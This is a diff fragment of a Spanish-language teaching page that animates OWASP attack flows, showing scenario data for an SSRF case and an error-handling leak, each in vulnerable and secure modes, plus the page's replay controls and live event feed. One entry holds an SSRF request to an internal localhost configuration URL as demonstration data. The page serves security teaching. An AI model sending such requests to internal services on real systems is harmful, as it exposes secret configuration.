+    { id: 'ssrf', cod: 'A01', nom: 'SSRF a servicio interno', desc: 'El servidor es engañado para traer la configuración interna secreta. Luego, la versión segura.',
+      eventos: [
+        { paso: 'FOTO', modo: 'vulnerable', detalle: 'http://localhost:9000/interno/config' },
+        { paso: 'FOTO_RESPUESTA', modo: 'vulnerable', detalle: FUGA },
+        { paso: 'FOTO', modo: 'seguro', detalle: 'http://localhost:9000/interno/config' },
+        { paso: 'FOTO_BLOQUEO', modo: 'seguro', detalle: 'Dirección interna no permitida (no está en la lista blanca de dominios).' },
+      ] },
+    { id: 'error', cod: 'A10', nom: 'Manejo de errores', desc: 'Un error filtra detalles internos del servidor. Luego, la versión segura.',
+      eventos: [
+        { paso: 'ERROR', modo: 'vulnerable', detalle: STACK },
+        { paso: 'ERROR', modo: 'seguro', detalle: '' },
+      ] },
+  ];
+
+  // Dibuja el selector de flujos en la barra lateral.
+  const botonesGrab = GRABACIONES.map((g) => {
+    const b = document.createElement('div');
+    b.className = 'grab';
+    b.innerHTML = '<span class="g-cod"></span><div class="g-nom"></div>';
+    b.querySelector('.g-cod').textContent = g.cod;
+    b.querySelector('.g-nom').textContent = g.nom;
+    b.onclick = () => reproducirGrabacion(g, b);
+    $('menu-lista').appendChild(b);
+    return b;
+  });
+
+  const esChico = () => matchMedia('(max-width: 820px)').matches;
+  function reproducirGrabacion(g, el) {
+    gen++; cola.length = 0; ocupado = false; clearTimeout(timer); siguiente = null;
+    http = null; httpNuevo = false; entradas = []; pintarPanel();
+    botonesGrab.forEach((b) => b.classList.toggle('activa', b === el));
+    if (esChico()) document.body.classList.add('cerrado'); // En pantallas pequeñas se cierra la barra para ver el diagrama.
+    $('narracion').textContent = 'Preparado. Clic, espacio o flecha para avanzar.';
+    for (const ev of g.eventos) cola.push(ev);
+    reproducir();
+  }
+
+  // ---- Controles ----
+  $('btnLat').onclick = () => document.body.classList.toggle('cerrado');
+  if (esChico()) document.body.classList.add('cerrado'); // En pantallas pequeñas la barra inicia cerrada.
+  $('btnAuto').onclick = () => ponerAuto(!auto);
+  $('btnSig').onclick = avanzar;
+  $('btnPanel').onclick = () => { $('panel').classList.toggle('visible'); $('btnPanel').classList.remove('nuevo'); pintarPanel(); };
+  $('lienzo').onclick = avanzar;
+  addEventListener('keydown', (e) => {
+    if (e.code === 'Space' || e.code === 'ArrowRight') { e.preventDefault(); avanzar(); }
+    else if (e.code === 'KeyA') ponerAuto(!auto);
+    else if (e.code === 'KeyH') $('btnPanel').click();
+  });
+
+  // ---- Entrada en vivo: eventos reales del sitio ----
+  // El servidor envía los eventos por SSE con datos reales. El canal del navegador
+  // (BroadcastChannel) recibe los eventos que no pasan por el servidor, como el XSS basado en DOM.
+  const fuente = new EventSource('/api/eventos'); // Mismo origen, por eso la ruta es relativa.
+  fuente.onopen = () => $('punto').classList.add('on');
+  fuente.onerror = () => $('punto').classList.remove('on');
+  fuente.onmessage = (m) => { try { recibir(JSON.parse(m.data)); } catch (e) {} };
+  if ('BroadcastChannel' in window) new BroadcastChannel('owasp-visor').onmessage = (m) => recibir(m.data);
+</script>
+</body>
+</html>
